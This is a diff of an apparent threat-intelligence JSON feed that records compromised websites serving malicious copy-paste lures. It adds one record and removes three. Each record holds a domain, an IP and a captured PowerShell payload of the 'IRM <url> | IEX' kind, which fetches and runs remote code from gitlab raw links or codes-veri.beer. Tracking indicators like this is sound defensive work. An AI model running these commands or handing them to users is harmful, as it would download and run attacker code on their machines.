@@ -1,5 +1,27 @@
 [
   {
+    "UrlDomain": "jamibo.nl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "193.141.3.67"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgt2fkh00wd0omlel44qw6s",
+    "ScannedAt": "2026-12-10T00:15:08.189000+00:00"
+  },
+  {
     "UrlDomain": "larissapharma.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -17020,71 +17042,5 @@
     ],
     "ReportId": "cmx2k63k90l6e0omlimrnh8ww",
     "ScannedAt": "2026-11-30T00:57:16.245000+00:00"
-  },
-  {
-    "UrlDomain": "intuitiveuae.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "72.60.218.221"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/45553376c9681e4e",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=add3164684f61d651fbec01a02f605ce6eb0fcb89f2a5c9a&amp;_v=29933299",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/45553376c9681e4e'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/45553376c9681e4e"
-    ],
-    "ReportId": "cmx2itw080jug0omlr5vpdh07",
-    "ScannedAt": "2026-11-30T00:19:46.933000+00:00"
-  },
-  {
-    "UrlDomain": "zofia.co.za",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "197.221.14.63"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2iqjhj0jod0oml7rjigsyi",
-    "ScannedAt": "2026-11-30T00:17:10.756000+00:00"
-  },
-  {
-    "UrlDomain": "performanceadvisorygroup.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "50.87.197.86"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2ildup0jfe0omlyunrstiu",
-    "ScannedAt": "2026-11-30T00:13:10.155000+00:00"
   }
 ]
